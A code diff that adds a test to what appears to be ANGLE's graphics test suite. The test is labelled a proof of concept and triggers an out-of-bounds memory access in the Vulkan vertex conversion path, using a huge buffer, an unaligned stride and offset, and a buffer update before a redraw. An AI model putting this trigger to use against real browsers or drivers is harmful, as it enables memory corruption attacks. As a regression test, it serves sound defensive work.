@@ -1376,6 +1376,75 @@ void main()
     EXPECT_PIXEL_COLOR_EQ(0, 0, GLColor::cyan);
 }
 
+// Tests
+TEST_P(BufferSubDataTest, VertexArrayVk_convertVertexBufferCPU)
+{
+    const char *kVS =
+        "attribute vec3 a_position;\n"
+        "void main() {\n"
+        "  gl_Position = vec4(a_position, 1.0);\n"
+        "  gl_PointSize = 1.0;\n"
+        "}\n";
+
+    const char *kFS =
+        "precision mediump float;\n"
+        "void main() {\n"
+        "  gl_FragColor = vec4(1.0, 0.0, 0.0, 1.0);\n"
+        "}\n";
+
+    ANGLE_GL_PROGRAM(program, kVS, kFS);
+    glUseProgram(program);
+
+    GLint positionLocation = glGetAttribLocation(program, "a_position");
+    printf("positionLocation: %d\n", positionLocation);
+    glEnableVertexAttribArray(positionLocation);
+
+    // Allocate 128MB buffer to force ScratchBuffer (native malloc) path
+    const GLsizeiptr bufferSize = 128 * 1024 * 1024;
+    std::vector<uint8_t> initialData(bufferSize);
+
+    GLuint positionBuffer;
+    glGenBuffers(1, &positionBuffer);
+    glBindBuffer(GL_ARRAY_BUFFER, positionBuffer);
+    glBufferData(GL_ARRAY_BUFFER, bufferSize, initialData.data(), GL_DYNAMIC_DRAW);
+
+    // Trigger CPU downgrade conversion with unaligned stride/offset
+    const GLsizei stride      = 13;
+    const GLintptr offset     = 1;
+    const GLint components    = 3;
+    const GLsizei typeSize    = 4;                      // sizeof(GLfloat)
+    const GLsizei elementSize = components * typeSize;  // 12
+
+    // Calculate vertexCount equivalent to Math.floor in JS
+    GLsizei vertexCount = ((bufferSize - offset - elementSize) / stride) + 1;
+
+    glVertexAttribPointer(positionLocation, components, GL_FLOAT, GL_FALSE, stride,
+                          (const void *)offset);
+
+    INFO() << "vertexAttribPointer error: 0x" << std::hex << glGetError();
+    INFO() << "vertexCount: " << vertexCount;
+
+    // First draw: establishes the conversion buffer
+    glDrawArrays(GL_POINTS, 0, vertexCount);
+
+    // CRITICAL: glFinish() forces GPU pipeline flush, preventing buffer reallocation
+    glFinish();
+    INFO() << "Error after first draw+finish: 0x" << std::hex << glGetError();
+
+    // SubData near the end - must be >= 12 bytes to break ANGLE's dirty-range short-circuit
+    GLintptr lastVertexStart = offset + (vertexCount - 1) * stride;
+    uint8_t updateData[12]   = {1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12};
+    glBufferSubData(GL_ARRAY_BUFFER, lastVertexStart, sizeof(updateData), updateData);
+
+    // Trigger partial update - THIS IS THE OOB!
+    glDrawArrays(GL_POINTS, 0, vertexCount);
+    INFO() << "Error after second draw: 0x" << std::hex << glGetError();
+
+    // Wait to ensure rendering completes / trigger crash
+    glFinish();
+    INFO() << "PoC completed without crashing (or crash was swallowed).";
+}
+
 // Verify that previous draws are not affected when a buffer is respecified with null data
 // and updated by calling map.
 TEST_P(BufferDataTestES3, BufferDataWithNullFollowedByMap)
